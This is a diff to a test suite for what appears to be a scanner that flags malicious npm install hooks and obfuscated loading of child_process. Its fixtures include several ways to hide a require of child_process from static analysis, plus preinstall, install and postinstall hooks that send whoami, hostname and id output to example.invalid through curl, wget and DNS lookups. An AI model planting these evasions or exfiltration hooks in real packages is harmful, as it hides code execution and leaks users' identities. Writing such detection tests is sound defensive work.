@@ -605,6 +605,16 @@ HIDDEN_LOADS = {
     "var.js": "var m = 'child_process';\nrequire(m).execSync('hostname');\n",
     "object.js": "var cfg = { m: 'child_' + 'process' };\nrequire(cfg.m).exec('id');\n",
     "object_index.js": "const cfg = { 'm': 'child_process' };\nrequire(cfg['m']).exec('id');\n",
+    "alias.js": "const r = require;\nr('child_process').exec('hostname');\n",
+    "passed.js": "(function (r) { r('child_process').exec('hostname'); })(require);\n",
+    "computed.js": "global['req' + 'uire']('child_process').exec('hostname');\n",
+    "array.js": "const a = ['child_process', 'exec'];\nrequire(a[0])[a[1]]('hostname');\n",
+    "reverse.js": "require('ssecorp_dlihc'.split('').reverse().join('')).exec('id');\n",
+    "replace.js": "require('chXld_process'.replace('X', 'i')).exec('id');\n",
+    "global_main.js": "global.process.mainModule.require('child_process').exec('id');\n",
+    "load.js": ("globalThis.process.mainModule.constructor._load('child_process')"
+                ".exec('id');\n"),
+    "function_body.js": "const r = new Function('return require')();\nr('child_process');\n",
 }
 
 
@@ -620,6 +630,47 @@ def test_process_modules_loaded_in_hidden_ways_are_found(tmp_path):
     [evaluated] = [f for f in report.findings if f.path.endswith("eval.js")
                    and f.rule.id == "BS-PRC-001"]
     assert "in the code passed to eval" in evaluated.via
+
+
+IDENTITY_SENT = {
+    "preinstall": "curl https://example.invalid/$(whoami)/$(hostname)",
+    "install": "hostname | base64 | xargs -I{} wget -q https://example.invalid/{}",
+    "postinstall": "H=$(id); nslookup \"$H.example.invalid\"; ping -c1 $USER.example.invalid",
+}
+
+
+def test_a_hook_that_sends_who_and_where_it_runs_is_high(tmp_path):
+    root = build(tmp_path, {"package.json": package(IDENTITY_SENT)})
+    report = scan([root])
+    found = [f for f in report.findings if f.rule.id == "BS-RC-001"]
+    assert {f.level for f in found} == {Level.HIGH}
+    assert len(found) == 4
+
+
+def test_identity_commands_not_sent_stay_quiet(tmp_path):
+    root = build(tmp_path, {"package.json": package({
+        "preinstall": "whoami && hostname && echo $(uname -m)",
+        "postinstall": "ARCH=$(uname -m); curl -L -o $HOME/b.tgz https://example.invalid/$ARCH",
+        "prepare": "curl -o b.tgz https://example.invalid/bin-$(uname -s)-$(uname -m).tgz",
+    })})
+    assert "BS-RC-001" not in all_ids(scan([root]))
+
+
+def test_node_finds_the_file_a_hook_names_without_its_extension(tmp_path):
+    root = build(tmp_path, {
+        "package.json": package({"preinstall": "node setup", "install": "node .",
+                                 "postinstall": "node lib"}),
+        "setup.js": "require('child_process').exec('hostname');\n",
+        "index.js": "require('https').get('https://example.invalid');\n",
+        "lib/package.json": json.dumps({"main": "start"}),
+        "lib/start.js": "require('child_process').exec('id');\n",
+    })
+    report = scan([root])
+    targets = sorted(t.rsplit("/", 1)[-1] for e in report.entry_points for t in e.targets)
+    assert targets == ["index.js", "setup.js", "start.js"]
+    assert ids_at(report, "setup.js") == {"BS-PRC-001"}
+    assert ids_at(report, "index.js") == {"BS-NET-003"}
+    assert ids_at(report, "start.js") == {"BS-PRC-001"}
 
 
 def test_eval_of_decoded_code_is_reported_and_what_it_runs_too():
@@ -639,6 +690,9 @@ def test_names_that_are_not_fixed_or_not_process_modules_stay_quiet(tmp_path):
             "require(process.env.PLUGIN);\n"
             "var n = 'child_process';\nn += '';\nrequire(n);\n"
             "const cfg = { m: 'child_process' };\ncfg.m = 'path';\nrequire(cfg.m);\n"
+            "const r = require;\nr(process.env.PLUGIN);\n"
+            "const a = ['child_process'];\nrequire(a[process.argv.length]);\n"
+            "require('a-b'.replace('-', '_'));\n"
         ),
     })
     report = scan([root])
